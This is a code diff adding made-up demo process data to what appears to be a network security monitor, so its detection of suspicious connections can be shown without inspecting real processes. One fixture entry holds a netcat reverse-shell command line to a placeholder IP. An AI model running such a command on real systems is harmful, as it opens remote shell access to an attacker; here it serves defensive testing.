@@ -129,10 +129,29 @@ class DemoResolver:
         pass
 
 
+DEMO_PROCESSES = {
+    7044: {'user': 'alice', 'exe': '/usr/bin/nc', 'cmdline': 'nc 203.0.113.66 4444 -e /bin/sh',
+           'cwd': '/tmp', 'parent_pid': 6990, 'parent_name': 'bash'},
+    7102: {'user': 'backup', 'exe': '/opt/backup/bin/backup-agent',
+           'cmdline': '/opt/backup/bin/backup-agent --upload /home', 'cwd': '/',
+           'parent_pid': 1, 'parent_name': 'systemd'},
+}
+
+
+def demo_inspector(pid: int) -> dict:
+    """Made-up process context for the made-up PIDs (never inspects real processes)"""
+    info = {'user': None, 'exe': None, 'cmdline': None, 'cwd': None, 'started': None,
+            'parent_pid': None, 'parent_name': None}
+    info.update(DEMO_PROCESSES.get(pid, {}))
+    if pid in DEMO_PROCESSES:
+        info['started'] = time.time() - 40
+    return info
+
+
 def main() -> int:
     config = {"delay_new": 8, "delay_closed": 8, "poll_interval": 1.0}
     collector = DemoCollector()
-    security = SecurityMonitor(quiet=True)
+    security = SecurityMonitor(quiet=True, process_inspector=demo_inspector)
     security.threat_intel.known_malicious_ips.add(MALICIOUS_IP)
     tracker = ConnectionTracker(config, collector=collector,
                                 traffic_monitor=DemoTraffic(collector),
